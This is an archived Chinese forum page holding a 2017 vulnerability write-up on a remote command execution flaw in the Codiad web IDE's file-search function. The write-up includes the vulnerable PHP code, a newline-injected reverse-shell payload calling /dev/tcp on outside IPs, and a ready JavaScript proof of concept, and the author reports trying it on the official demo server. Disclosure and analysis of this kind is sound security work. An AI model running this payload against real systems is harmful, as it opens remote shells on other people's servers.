@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Codiad开源IDE远程命令执行漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Codiad开源IDE远程命令执行漏洞</h1>
+
+<div class="meta">
+
+作者：WangYihang
+
+<br>
+
+发布时间：2017-08-02 09:15:41
+
+<br>
+
+浏览：18329
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Codiad开源IDE远程命令执行漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-08-02 09:15:41</span>
+<span class="meta_comments"><a href="articles-41419.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-11019.html" title="WangYihang" rel="author" class="article-meta-data"><i class="fa fa-user"></i>WangYihang</a></span>
+                        <span class="meta_eyes">18329</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h4>简介 :</h4>
+<pre><code>Codiad 是一个开源基于Web的IDE应用程序，用于在线编写和编辑代码。
+
+这个应用程序采用PHP开发，并且不需要一个SQL数据库，数据是存储在一个JSON格式的文件中。
+
+它的界面包含三个面板：
+
+项目/文件管理器具
+
+代码编辑器
+
+菜单/功能</code></pre>
+<h4>仓库 :</h4>
+<p><a href="https://github.com/Codiad/Codiad" target="_blank">https://github.com/Codiad/Codiad</a>
+环境搭建 :</p>
+<h4>基础环境 :</h4>
+<hr>
+<h2>PHP 7.0.20-2 (cli) (built: Jun 14 2017 05:30:04) ( NTS )
+Copyright (c) 1997-2017 The PHP Group
+Zend Engine v3.0.0, Copyright (c) 1998-2017 Zend Technologies
+with Zend OPcache v7.0.20-2, Copyright (c) 1999-2017, by Zend Technologies</h2>
+<p>Server version: Apache/2.4.25 (Debian)
+Server built:   2017-06-20T19:31:51</p>
+<h4>PHP扩展</h4>
+<pre><code>apt install php7.0-mbstring
+apt install php7.0-zip</code></pre>
+<h4>PHP 配置</h4>
+<pre><code>vim /etc/php/7.0/apache2/php.ini
+zend.multibyte = On</code></pre>
+<h4>应用环境 :</h4>
+<hr>
+<pre><code>cd /var/www/html
+git clone https://github.com/Codiad/Codiad.git
+cd Codiad
+cp config.example.php config.php
+chmod o+w workspace
+chmod o+w plugins
+chmod o+w data
+chmod o+w themes
+chmod o+w config.php</code></pre>
+<p>问题 : </p>
+<ol>
+<li>注意到这里在配置环境的时候需要给 config.php 写权限
+隐隐感觉到可能会存在问题...</li>
+<li>其他可以写的目录也可能为写入 shell 提供便利</li>
+</ol>
+<h4>创建项目</h4>
+<p>这里笔者将项目根目录放置于 : /root/pentest/
+需要为这个目录赋予写权限</p>
+<pre><code>chmod o+w /root/pentest</code></pre>
+<p>在这个文件夹下面创建一个 php 文件
+index.php</p>
+<pre><code>&lt;?php phpinfo();?&gt;</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170728121037fbbc126378aa68.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170728121037fbbc126378aa68.png" class="size-full visible animated" width="455px"></a></div><p></p>
+<p>开始测试 :</p>
+<ol>
+<li>首先验证一下之前在 XMAN 中发现的命令执行漏洞是否可用</li>
+</ol>
+<p>找到文件搜索功能 :</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17072812114b71b1f2210de7e7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17072812114b71b1f2210de7e7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>我们已经知道这个目录下面是存在文件 : index.php</p>
+<pre><code>&lt;?php phpinfo();?&gt;</code></pre>
+<p>直接搜索 phpinfo
+抓包分析 :</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170728121133552770125137ad.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170728121133552770125137ad.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281211738374216d751f29.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281211738374216d751f29.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281211f6e298dd9acbc14e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281211f6e298dd9acbc14e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>白盒分析 :</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281212e90558cd2de25d03.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281212e90558cd2de25d03.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281212f1a23e3c3d1b17bb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281212f1a23e3c3d1b17bb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170728121396774627c41e3c24.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170728121396774627c41e3c24.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>// ./components/filemanager/controller.php</p>
+<pre><code>    public function search()
+    {
+        if (!function_exists('shell_exec')) {
+            $this-status = "error";
+            $this-message = "Shell_exec() Command Not Enabled.";
+        } else {
+            if ($_GET['type'] == 1) {
+                $this-path = WORKSPACE;
+            }
+            $input = str_replace('"', '', $this-search_string);
+            $input = preg_quote($input);
+            $output = shell_exec('find -L ' . $this-path . ' -iregex  ".*' . $this-search_file_type  . '" -type f | xargs grep -i -I -n -R -H "' . $input . '"');
+            $output_arr = explode("\n", $output);
+            $return = array();
+            foreach ($output_arr as $line) {
+                $data = explode(":", $line);
+                $da = array();
+                if (count($data)  2) {
+                    $da['line'] = $data[1];
+                    $da['file'] = str_replace($this-path, '', $data[0]);
+                    $da['result'] = str_replace($this-root, '', $data[0]);
+                    $da['string'] = str_replace($data[0] . ":" . $data[1] . ':', '', $line);
+                    $return[] = $da;
+                }
+            }
+            if (count($return)==0) {
+                $this-status = "error";
+                $this-message = "No Results Returned";
+            } else {
+                $this-status = "success";
+                $this-data = '"index":' . json_encode($return);
+            }
+        }
+        $this-respond();
+    }</code></pre>
+<p>// 重点在这句 , shell_exec 执行了系统命令 , 而且参数是我们可控的</p>
+<pre><code>$output = shell_exec('find -L ' . $this-path . ' -iregex  ".*' . $this-search_file_type  . '" -type f | xargs grep -i -I -n -R -H "' . $input . '"');</code></pre>
+<p>// 可控参数有 : 
+// $this-path
+// $this-search_file_type
+// $input</p>
+<p>根据这三个参数向上溯源可以发现 :</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17072812135e0d1cff1928b0d6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17072812135e0d1cff1928b0d6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170728121387943106402ab2ca.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170728121387943106402ab2ca.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281213e588dbc18d56fc62.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281213e588dbc18d56fc62.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17072812136c2abd802b57c029.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17072812136c2abd802b57c029.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>可以很容易就发现 , $this-search_file_type 这个参数是直接从 POST 参数中取出来的, 并没有经过任何过滤</p>
+<p>这样一个命令执行漏洞就已经产生了</p>
+<p>我们来查一下 shell_exec 函数的细节 :</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281214507c39a20bf3188b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281214507c39a20bf3188b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>通过 shell 环境执行命令，并且将完整的输出以字符串的方式返回。</p>
+<p>而通过 shell 环境执行命令是可以使用换行符号的 , 这样很容易就可以执行我们的任意命令</p>
+<h1>构造命令 :</h1>
+<pre><code>find -L /home/pentest -iregex  ".*SniperOJ"
+/bin/bash -c 'sh -i &amp; /dev/tcp/120.24.215.80/8888 0&amp;1'
+grep "SniperOJ" -type f | xargs grep -i -I -n -R -H "php"</code></pre>
+<p>也就是 </p>
+<pre><code>search_file_type = SniperOJ"%0a%2Fbin%2Fbash+-c+%27sh+i+%26+%2Fdev%2Ftcp%2F8.8.8.8%2F8888+0%261%27%0agrep%20"SniperOJ</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281214a646a1d1e94be504.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281214a646a1d1e94be504.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>记得之前测试 Codiad 的官方 Demo 的时候 , 发现在创建项目的时候是可以直接使用 git 仓库进行创建的
+所以说 , Demo所在的服务器是必然可以访问互联网的
+那么我们接下来如果对官方 Demo 进行测试 , 应该也是可以成功的
+接下来我们测试一下官方 Demo</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281215b331063679dbbe21.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281215b331063679dbbe21.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17072812156b45e6c0983d1948.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17072812156b45e6c0983d1948.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17072812158f53ea40122c3f05.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17072812158f53ea40122c3f05.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281216f438e1f216daa8e3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281216f438e1f216daa8e3.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17072812160f90ebbd536d6cff.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17072812160f90ebbd536d6cff.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707281216d834dff53e9e042d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707281216d834dff53e9e042d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17072812164f0aa57608b21426.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17072812164f0aa57608b21426.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>黑盒测试问题汇总 :</p>
+<ol>
+<li>安装的时候似乎可以任意制定项目路径 , 但是安装完成后就不能随意指定项目路径了 , 被允许的路径有 : /home/ 以及 /var/www/</li>
+<li>官方 Demo 中虽然不允许输入绝对路径创建项目 , 但是可以使用 git 来拉取远程的仓库</li>
+<li>官方 Demo 访问 <a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fdemo.codiad.com%2Fi%2F202118236174%2Fworkspace" target="_blank">http://demo.codiad.com/i/202118236174/workspace</a> 则会 500 错误
+POC</li>
+</ol>
+<pre><code>ip="8.8.8.8";
+port="8888";
+$.get("/components/project/controller.php?action=get_current",function(d){p=JSON.parse(d)['data']['path'];$.post("/components/filemanager/controller.php?action=search&amp;path="+p,{"search_file_type":"\"\n/bin/bash -c 'sh -i &amp;/dev/tcp/"+ip+"/"+port+" 0&amp;1'\ngrep \"",});});</code></pre>
+<p>Github : 
+<a href="https://github.com/WangYihang/Codiad-Remote-Code-Execute-Exploit" target="_blank">https://github.com/WangYihang/Codiad-Remote-Code-Execute-Exploit</a></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11019.html"><span>WangYihang</span></a><span class="posts">3篇文章</span><span class="posts">5篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
